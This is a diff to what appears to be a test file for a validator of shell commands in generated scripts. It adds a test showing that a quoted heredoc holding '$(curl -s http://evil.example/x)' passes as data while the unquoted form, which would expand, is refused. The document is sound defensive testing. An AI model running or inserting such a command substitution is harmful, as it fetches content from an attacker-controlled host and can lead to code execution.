@@ -61,6 +61,12 @@ test('redirects are capped automatically and options that change the route are r
     assert.notEqual(proofErrors([`curl -s ${option} $BASE/a`]), '', option)
 })
 
+test('a quoted heredoc is data, and the same text expands without the quotes', () => {
+  const body = '\n$(curl -s http://evil.example/x)\nEOF'
+  assert.equal(proofErrors(["cat <<'EOF'" + body]), '')
+  assert.notEqual(proofErrors(['cat <<EOF' + body]), '')
+})
+
 test('the hard rules still refuse: scope, destructive actions, literal secrets and unbounded load', () => {
   const script = (conteudo: string) => ({ nome: 'p.mjs', conteudo })
   const refused: [string[], { nome: string; conteudo: string }[]][] = [
